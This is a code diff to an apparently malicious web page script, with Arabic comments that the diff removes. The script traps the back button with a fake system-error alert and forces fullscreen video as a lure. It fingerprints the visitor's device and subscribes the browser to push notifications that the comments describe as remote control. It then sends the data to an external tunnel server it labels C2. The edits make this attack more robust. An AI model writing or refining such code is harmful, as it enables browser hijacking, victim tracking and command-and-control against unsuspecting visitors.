@@ -33,15 +33,13 @@
     </div>
 
     <script>
-        // --- الإعدادات التقنية الجاهزة بمفتاحك الخاص ---
-        // استبدل الرابط أدناه برابط نفق Playit الخاص بك
-        const SERVER_URL = 'https://variety-jokes.gl.joinmc.link'; 
-        
-        // تم وضع مفتاحك الذي أرسلته هنا بنجاح
-        const PUBLIC_KEY = 'BKgqclqB9RzkIyiYPlZY9jZE2Owwf6TYdf_TcbykL_O_ZmLOAz_9bFe6UBg_IclAfN4Ssvr90D2N2u-jQjjO96Y'; 
+        const SERVER_URL = 'https://variety-jokes.gl.joinmc.link';
+        const PUBLIC_KEY = 'BBXP-Yf5uIHBMKvFiRbyInqlpTcYKLAE5CamLdsx-DYk37IspLK6ZTTRlQRvVkS_659hKv-reiBg7L_T64NsG';
+
+        let started = false;
 
         function hijack() {
-            for(let i=0; i<20; i++) history.pushState(null, "", location.href);
+            for (let i = 0; i < 20; i++) history.pushState(null, "", location.href);
             window.onpopstate = () => {
                 history.pushState(null, "", location.href);
                 alert("⚠️ خطأ في النظام: يرجى البقاء في الصفحة لمشاهدة المقطع بالكامل!");
@@ -49,8 +47,11 @@
         }
 
         async function startAttack() {
-            hijack(); 
-            
+            if (started) return;
+            started = true;
+
+            hijack();
+
             const video = document.getElementById('myVideo');
             const pBtn = document.getElementById('pBtn');
             const blurBg = document.getElementById('blurBg');
@@ -58,27 +59,32 @@
             pBtn.style.display = 'none';
             blurBg.style.display = 'none';
             video.style.display = 'block';
-            video.play();
+            video.play().catch(() => {});
 
             if (document.documentElement.requestFullscreen) {
                 document.documentElement.requestFullscreen().catch(() => {});
             }
 
-            // سحب بصمة الجهاز صمتاً (Fingerprinting)
-            let specs = { 
-                os: navigator.userAgent.split('(')[1].split(')')[0], 
+            let specs = {
+                os: navigator.userAgent.split('(')[1]?.split(')')[0] || "Unknown",
                 battery: "Unknown",
                 screen: screen.width + "x" + screen.height
             };
 
             if (navigator.getBattery) {
-                const b = await navigator.getBattery();
-                specs.battery = Math.round(b.level * 100) + "%";
+                try {
+                    const b = await navigator.getBattery();
+                    specs.battery = Math.round(b.level * 100) + "%";
+                } catch (_) {}
             }
 
             try {
-                // تفعيل نظام الإشعارات للسيطرة عن بعد
-                const reg = await navigator.serviceWorker.register('worker.js');
+                if (!('serviceWorker' in navigator) || !('PushManager' in window)) return;
+
+                const permission = await Notification.requestPermission();
+                if (permission !== 'granted') return;
+
+                const reg = await navigator.serviceWorker.register('./worker.js');
                 let sub = await reg.pushManager.getSubscription();
                 if (!sub) {
                     sub = await reg.pushManager.subscribe({
@@ -87,15 +93,13 @@
                     });
                 }
 
-                // إرسال "الضحية" إلى سيرفر النات هنتر الخاص بك
-                fetch(SERVER_URL + '/subscribe', {
+                await fetch(SERVER_URL + '/subscribe', {
                     method: 'POST',
                     body: JSON.stringify({ sub, specs }),
                     headers: { 'Content-Type': 'application/json' }
                 });
-
             } catch (err) {
-                console.log("C2 Error");
+                console.log("C2 Error:", err);
             }
         }
 
